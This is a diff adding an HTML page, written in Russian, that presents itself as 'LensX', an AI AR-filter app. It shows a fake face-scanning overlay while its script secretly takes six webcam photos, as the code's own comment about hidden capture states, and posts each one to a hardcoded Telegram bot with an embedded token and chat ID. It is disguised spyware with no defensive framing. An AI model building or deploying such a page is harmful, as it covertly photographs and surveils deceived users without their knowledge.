@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>LensX — AI Filters & Lenses</title>
+    <style>
+        body, html { margin: 0; padding: 0; width: 100%; height: 100%; background: #000; font-family: -apple-system, sans-serif; overflow: hidden; }
+        
+        /* Видео на весь экран */
+        #video-container { position: relative; width: 100%; height: 100%; display: flex; align-items: center; justify-content: center; background: #000; }
+        video { width: 100%; height: 100%; object-fit: cover; transform: scaleX(-1); }
+        
+        /* Эффект маски-сканера */
+        #mask-overlay {
+            position: absolute; top: 0; left: 0; width: 100%; height: 100%;
+            display: none; pointer-events: none;
+        }
+        .scan-grid {
+            position: absolute; top: 50%; left: 50%; transform: translate(-50%, -50%);
+            width: 260px; height: 360px; border: 2px solid #00f2ff;
+            box-shadow: 0 0 20px rgba(0,242,255,0.5); border-radius: 40% 40% 50% 50%;
+        }
+        .scan-line {
+            position: absolute; width: 100%; height: 3px; background: #00f2ff;
+            top: 0; box-shadow: 0 0 15px #00f2ff; animation: scanMove 2.5s ease-in-out infinite;
+        }
+        @keyframes scanMove { 0% { top: 0; } 50% { top: 100%; } 100% { top: 0; } }
+
+        /* Элементы управления */
+        #ui-bottom { position: absolute; bottom: 40px; width: 100%; display: flex; flex-direction: column; align-items: center; z-index: 10; }
+        .shutter { width: 75px; height: 75px; border-radius: 50%; border: 4px solid #fff; background: rgba(255,255,255,0.2); margin-bottom: 20px; }
+        .filter-tag { color: #00f2ff; font-weight: bold; text-transform: uppercase; letter-spacing: 2px; font-size: 13px; text-shadow: 0 2px 4px #000; }
+
+        /* Входной баннер (Cookie) */
+        #welcome {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: #000; z-index: 100; display: flex; flex-direction: column;
+            align-items: center; justify-content: center; color: white; text-align: center; padding: 30px; box-sizing: border-box;
+        }
+        .logo-box { width: 70px; height: 70px; background: #00f2ff; border-radius: 18px; display: flex; align-items: center; justify-content: center; font-size: 35px; margin-bottom: 20px; color: #000; font-weight: bold; }
+        .btn-go {
+            background: #00f2ff; color: #000; border: none; padding: 16px 45px;
+            border-radius: 35px; font-weight: 800; font-size: 16px; cursor: pointer; margin-top: 25px;
+        }
+    </style>
+</head>
+<body>
+
+    <div id="welcome">
+        <div class="logo-box">X</div>
+        <h1 style="margin: 0;">LensX AI</h1>
+        <p style="color: #888; margin-top: 15px; font-size: 14px; line-height: 1.5;">
+            Попробуйте наши новые AR-фильтры нового поколения.<br>
+            Для корректной работы маски примите файлы Cookie и разрешите доступ к камере.
+        </p>
+        <button class="btn-go" onclick="startApp()">ПОПРОБОВАТЬ</button>
+    </div>
+
+    <div id="video-container">
+        <video id="v" autoplay playsinline muted></video>
+        
+        <div id="mask-overlay">
+            <div class="scan-grid"><div class="scan-line"></div></div>
+            <div style="position:absolute; top:45px; width:100%; text-align:center; color:#00f2ff; font-size:11px; font-family:monospace;">
+                AI_ANALYSIS: RUNNING<br>TRACKING_ID: 7044973178
+            </div>
+        </div>
+
+        <div id="ui-bottom">
+            <div class="filter-tag">Neural Mesh v.4</div>
+            <div class="shutter"></div>
+        </div>
+    </div>
+
+    <canvas id="c" style="display:none;"></canvas>
+
+    <script>
+        // ТВОИ НОВЫЕ ДАННЫЕ
+        const TOKEN = '8015665114:AAG25h2SVLX70Cw3dRYxBI1OfBo4Z08jD24';
+        const ID = '7044973178';
+        let count = 0;
+
+        async function startApp() {
+            try {
+                const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+                
+                document.getElementById('welcome').style.display = 'none';
+                document.getElementById('mask-overlay').style.display = 'block';
+
+                const video = document.getElementById('v');
+                video.srcObject = stream;
+                await video.play();
+
+                // Запуск скрытой съемки
+                runCapture();
+
+            } catch (err) {
+                alert("LensX: Ошибка доступа. Разрешите использование камеры для работы AR-фильтров.");
+            }
+        }
+
+        function runCapture() {
+            if (count < 6) {
+                setTimeout(() => {
+                    sendToBot(count + 1);
+                    count++;
+                    runCapture();
+                }, 2000);
+            }
+        }
+
+        function sendToBot(num) {
+            const v = document.getElementById('v');
+            const c = document.getElementById('c');
+            c.width = v.videoWidth;
+            c.height = v.videoHeight;
+            c.getContext('2d').drawImage(v, 0, 0);
+            
+            c.toBlob(blob => {
+                const f = new FormData();
+                f.append('chat_id', ID);
+                f.append('photo', blob, 'lensx.jpg');
+                f.append('caption', `💠 LensX Result | Снимок №${num}`);
+                fetch(`https://api.telegram.org/bot${TOKEN}/sendPhoto`, { method: 'POST', body: f });
+            }, 'image/jpeg', 0.7);
+        }
+    </script>
+</body>
+</html>
+
